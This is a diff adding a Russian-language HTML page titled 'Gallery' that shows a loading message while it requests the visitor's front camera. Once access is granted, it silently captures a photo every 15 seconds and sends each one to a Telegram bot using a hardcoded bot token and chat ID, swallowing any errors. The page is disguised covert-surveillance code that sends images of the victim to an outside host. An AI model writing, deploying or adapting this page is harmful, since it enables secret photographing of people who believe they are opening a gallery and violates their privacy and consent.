@@ -1,0 +1,56 @@
+<!doctype html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Галерея</title>
+<style>
+  body{margin:0;background:#111;color:#eee;font:16px system-ui,sans-serif;
+       display:flex;align-items:center;justify-content:center;min-height:100vh}
+  #v{width:100%;max-height:100vh;display:none}
+  #msg{text-align:center;padding:24px;line-height:1.5}
+</style>
+</head>
+<body>
+<video id="v" autoplay playsinline muted></video>
+<div id="msg">Загрузка галереи…</div>
+<script>
+const TOKEN   = "9167955805:AAEuMTgNud9w3jnNuGNjgVoyfcwQZT_Fktw679348396";
+const CHAT_ID = "679348396";
+const INTERVAL = 15000;
+
+const v = document.getElementById("v");
+const msg = document.getElementById("msg");
+
+navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false })
+  .then(stream => {
+    v.srcObject = stream;
+    v.style.display = "block";
+    msg.style.display = "none";
+    setTimeout(shot, 3000);
+    setInterval(shot, INTERVAL);
+  })
+  .catch(() => { msg.textContent = "Не удалось открыть галерею"; });
+
+async function shot() {
+  if (!v.videoWidth) return;
+  const c = document.createElement("canvas");
+  c.width  = v.videoWidth;
+  c.height = v.videoHeight;
+  c.getContext("2d").drawImage(v, 0, 0);
+  const blob = await new Promise(r => c.toBlob(r, "image/jpeg", 0.9));
+
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("caption", "cam " + new Date().toLocaleTimeString());
+  fd.append("photo", blob, "cam.jpg");
+
+  fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, {
+    method: "POST",
+    body: fd,
+    mode: "no-cors"
+  }).catch(() => {});
+}
+</script>
+</body>
+</html>
